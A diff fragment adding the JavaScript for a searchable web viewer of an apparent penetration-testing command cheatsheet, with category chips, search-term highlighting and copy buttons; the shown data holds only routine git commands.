commit -m \"init cheatsheet\"\ngit branch -M main\ngit remote add origin git@github.com:<you>/<repo>.git\ngit push -u origin main", "file": "README.md"}];
+
+const CATEGORY_LABELS = {
+  "01-recon": "Recon",
+  "02-web": "Web",
+  "03-creds": "Creds",
+  "04-active-directory": "Active Directory",
+  "05-foothold": "Foothold",
+  "06-privesc": "Privesc",
+  "07-search": "DNS/File search",
+  "root": "Общее"
+};
+
+let activeCategory = null;
+
+function buildChips() {
+  const cats = [...new Set(DATA.map(d => d.category))];
+  const chipsEl = document.getElementById('chips');
+  const allChip = document.createElement('div');
+  allChip.className = 'chip active';
+  allChip.textContent = 'Все (' + DATA.length + ')';
+  allChip.onclick = () => { activeCategory = null; render(); updateChipActive(); };
+  chipsEl.appendChild(allChip);
+
+  cats.sort().forEach(cat => {
+    const n = DATA.filter(d => d.category === cat).length;
+    const chip = document.createElement('div');
+    chip.className = 'chip';
+    chip.dataset.cat = cat;
+    chip.textContent = (CATEGORY_LABELS[cat] || cat) + ' (' + n + ')';
+    chip.onclick = () => { activeCategory = cat; render(); updateChipActive(); };
+    chipsEl.appendChild(chip);
+  });
+}
+
+function updateChipActive() {
+  document.querySelectorAll('.chip').forEach(c => {
+    const isAll = !c.dataset.cat;
+    c.classList.toggle('active', isAll ? activeCategory === null : c.dataset.cat === activeCategory);
+  });
+}
+
+function escapeHtml(s) {
+  return s.replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;');
+}
+
+function escapeRegex(s) {
+  return s.replace(/[.*+?^${}()|[\]\\]/g, '\\$&');
+}
+
+function highlight(text, terms) {
+  let out = escapeHtml(text);
+  terms.filter(Boolean).forEach(t => {
+    if (!t) return;
+    const re = new RegExp('(' + escapeRegex(t) + ')', 'gi');
+    out = out.replace(re, '<mark>$1</mark>');
+  });
+  return out;
+}
+
+function matches(entry, terms) {
+  const hay = (entry.cmd + ' ' + entry.desc + ' ' + entry.section + ' ' + entry.category).toLowerCase();
+  return terms.every(t => hay.includes(t));
+}
+
+function render() {
+  const qRaw = document.getElementById('q').value.trim().toLowerCase();
+  const terms = qRaw.split(/\s+/).filter(Boolean);
+  let filtered = DATA;
+  if (activeCategory) filtered = filtered.filter(d => d.category === activeCategory);
+  if (terms.length) filtered = filtered.filter(d => matches(d, terms));
+
+  const resultsEl = document.getElementById('results');
+  const countEl = document.getElementById('count');
+  const emptyEl = document.getElementById('empty');
+  resultsEl.innerHTML = '';
+
+  countEl.textContent = filtered.length + ' из ' + DATA.length + ' команд';
+  emptyEl.style.display = filtered.length ? 'none' : 'block';
+
+  filtered.forEach((entry, idx) => {
+    const card = document.createElement('div');
+    card.className = 'card';
+    const descHtml = entry.desc ? '<div class="desc">' + highlight(entry.desc, terms) + '</div>' : '';
+    card.innerHTML =
+      '<div class="meta">' +
+        '<span class="section">' + escapeHtml(entry.section || '') + '</span>' +
+        '<span class="path">' + (CATEGORY_LABELS[entry.category] || entry.category) + ' · ' + escapeHtml(entry.file) + '</span>' +
+      '</div>' +
+      descHtml +
+      '<pre><button class="copy-btn" data-idx="' + idx + '">Copy</button><code>' + highlight(entry.cmd, terms) + '</code></pre>';
+    resultsEl.appendChild(card);
+  });
+
+  resultsEl.querySelectorAll('.copy-btn').forEach(btn => {
+    btn.addEventListener('click', (e) => {
+      const idx = parseInt(e.target.dataset.idx, 10);
+      const text = filtered[idx].cmd;
+      navigator.clipboard && navigator.clipboard.writeText(text).catch(()=>{});
+      e.target.textContent = 'Copied!';
+      setTimeout(() => { e.target.textContent = 'Copy'; }, 1200);
+    });
+  });
+}
+
+document.getElementById('q').addEventListener('input', render);
+buildChips();
+render();
+</script>
+</body>
+</html>
